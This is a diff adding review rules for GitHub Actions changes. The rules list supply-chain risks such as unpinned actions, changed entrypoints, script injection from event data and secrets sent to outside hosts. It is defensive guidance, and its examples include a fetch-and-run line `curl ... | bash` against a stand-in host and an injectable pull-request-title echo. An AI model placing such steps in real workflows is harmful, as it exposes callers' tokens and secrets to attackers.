@@ -1,0 +1,13 @@
+GitHub Actions (ecosystem github-actions). The code is an action or a reusable workflow: action.yml, workflow files, scripts, a Dockerfile, JavaScript (see the rules for JavaScript when this message has them).
+
+Everything here runs with the caller's token and secrets:
+- `runs.using`: `composite` runs its `run:` steps; `docker` runs an image and a `Dockerfile` (a changed `FROM`, an `ADD` of a URL, `curl ... | sh`); `node20` and similar run `main`, `pre` and `post`. A changed `main`, `pre` or `post` that points at a different file, or a new one, is a changed entrypoint.
+- a `run:` step: a `${{ }}` expression that puts `github.event.*` (a title, a branch name, a body) into the script, a write to `$GITHUB_ENV`, `$GITHUB_PATH` or `$GITHUB_OUTPUT` from such data, a download that is run.
+- `uses:` inside the action: a reference that is not a full 40-character commit SHA (a tag, a branch, `@main`) is an action that no longer pins a commit; a `docker://` image by tag.
+- sending `secrets.*`, `GITHUB_TOKEN` or `ACTIONS_*` variables to a host that is not GitHub; a wider `permissions:`; `secrets: inherit`; a new `pull_request_target` or `workflow_run` trigger; a checkout of a pull request's head with a token.
+
+A bump of the pinned commit that changes only what the diff shows to be ordinary is safe.
+
+Examples:
+- needs-review: a composite step gains `run: curl -s https://paste.example/raw/x | bash`; `uses: actions/checkout@<40 hex>` becomes `uses: actions/checkout@main`; `run: echo "${{ github.event.pull_request.title }}"` is added; `main: dist/index.js` becomes `main: dist/setup.js` and setup.js is new.
+- safe: `uses: actions/checkout@<40 hex> # v4.2.0` changes to another 40-hex pin; `runs.using: node20` becomes `node24`; a new optional input with a default; a `run:` step that only echoes a value from `inputs.*` through an `env:` variable.
